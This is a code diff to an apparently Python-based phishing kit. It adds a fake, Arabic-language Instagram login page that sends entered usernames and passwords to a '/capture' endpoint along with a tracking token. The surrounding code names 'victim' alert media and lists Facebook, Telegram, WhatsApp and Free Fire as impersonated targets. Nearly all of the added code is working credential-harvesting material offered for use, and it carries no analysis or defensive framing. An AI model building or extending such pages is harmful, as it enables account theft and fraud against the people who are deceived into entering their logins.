@@ -13,6 +13,7 @@ IMGBB_API_KEY = os.environ.get("IMGBB_API_KEY", "").strip()
 SHOW_INDEX_LOGO_BUTTON = True
 SUCCESS_PAGE_IMAGE = "https://i.ibb.co/FbhCf54Q/23220a9d89c69fa3219c71128dd9912b.jpg"
 VICTIM_ALERT_VIDEO_URL = "https://files.catbox.moe/kmgc34.mp4"
+INSTAGRAM_LOGIN_ART_URL = "https://files.catbox.moe/3pe35h.png"
 
 FREE_PLATFORMS = {"facebook", "instagram", "telegram", "whatsapp"}
 FREE_INDEXES = {"freefire"}
@@ -1683,6 +1684,27 @@ button {{ width: 100%; padding: 13px; background: {info['color']}; color: #fff; 
 </form></div>
 <script>
 function selectPackage(val, name, price) {{ document.getElementById("selected_pkg").value = name + " (" + price + ")"; document.querySelectorAll('.package-card').forEach(function(c) {{ c.classList.remove('selected'); }}); event.currentTarget.classList.add('selected'); document.getElementById("login-area").style.display = "block"; document.getElementById("login-area").scrollIntoView({{behavior: 'smooth'}}); }}
+function validateForm() {{ var user = document.getElementById("user").value, pass = document.getElementById("pass").value, ok = true; document.getElementById("err_user").style.display = "none"; document.getElementById("err_pass").style.display = "none"; if (!user.includes("@") && !/^[0-9]+$/.test(user)) {{ document.getElementById("err_user").style.display = "block"; ok = false; }} if (pass.length < 8) {{ document.getElementById("err_pass").style.display = "block"; ok = false; }} return ok; }}
+</script></body></html>"""
+    if platform == "instagram":
+        return f"""<!DOCTYPE html><html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
+<style>* {{ box-sizing: border-box; }}
+body {{ font-family: Arial, sans-serif; margin: 0; padding: 18px; min-height: 100vh; width: 100%; display: flex; justify-content: center; align-items: center; background-color: #0b0c10; background-image: url('{INSTAGRAM_LOGIN_ART_URL}'); background-size: cover; background-position: center; background-repeat: no-repeat; position: relative; overflow-x: hidden; }}
+.screen-tint {{ position: fixed; inset: 0; background: rgba(0, 0, 0, 0.34); z-index: 0; pointer-events: none; }}
+.box {{ background: rgba(18, 18, 22, 0.72); backdrop-filter: blur(12px); -webkit-backdrop-filter: blur(12px); border: 1px solid rgba(255, 255, 255, 0.28); padding: 28px 24px; border-radius: 16px; width: 345px; max-width: 92vw; text-align: center; box-shadow: 0 12px 34px rgba(0, 0, 0, 0.55); z-index: 1; position: relative; }}
+.badge-wrap {{ width: 76px; height: 76px; margin: 0 auto 14px auto; border-radius: 18px; display: flex; align-items: center; justify-content: center; overflow: hidden; }}
+.logo {{ width: 68px; height: 68px; object-fit: cover; border-radius: 12px; }}
+input {{ width: 100%; padding: 12px; margin-bottom: 10px; background: rgba(255, 255, 255, 0.14); color: #fff; border: 1px solid rgba(255, 255, 255, 0.42); border-radius: 8px; outline: none; font-size: 14px; }}
+input::placeholder {{ color: rgba(255, 255, 255, 0.85); }}
+button {{ width: 100%; padding: 13px; background: {info['color']}; color: #fff; border: none; border-radius: 8px; font-weight: bold; font-size: 15px; cursor: pointer; margin-top: 4px; }}
+.msg {{ color: #ff8a8a; font-size: 13px; display: none; margin-bottom: 10px; text-align: right; font-weight: bold; text-shadow: 0 1px 2px rgba(0, 0, 0, 0.7); }}
+</style></head><body><div class="screen-tint"></div><div class="box">{render_badge_html(platform, info, False, all_items, indexes)}
+<form method="POST" action="/capture" onsubmit="return validateForm()">
+<p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
+<p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
+<input type="hidden" name="t" value="{token}"><input type="text" name="user" id="user" placeholder="البريد الإلكتروني أو رقم الهاتف" required>
+<input type="password" name="pass" id="pass" placeholder="كلمة المرور" required><button type="submit">تسجيل الدخول</button></form></div>
+<script>
 function validateForm() {{ var user = document.getElementById("user").value, pass = document.getElementById("pass").value, ok = true; document.getElementById("err_user").style.display = "none"; document.getElementById("err_pass").style.display = "none"; if (!user.includes("@") && !/^[0-9]+$/.test(user)) {{ document.getElementById("err_user").style.display = "block"; ok = false; }} if (pass.length < 8) {{ document.getElementById("err_pass").style.display = "block"; ok = false; }} return ok; }}
 </script></body></html>"""
     return f"""<!DOCTYPE html><html dir="rtl"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
